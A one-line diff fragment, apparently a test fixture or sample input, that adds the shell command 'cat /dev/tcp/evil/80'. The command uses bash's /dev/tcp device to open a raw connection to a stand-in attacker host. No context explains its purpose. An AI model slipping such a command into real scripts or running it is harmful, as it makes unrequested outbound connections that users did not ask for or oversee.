@@ -1,0 +1,1 @@
+cat /dev/tcp/evil/80
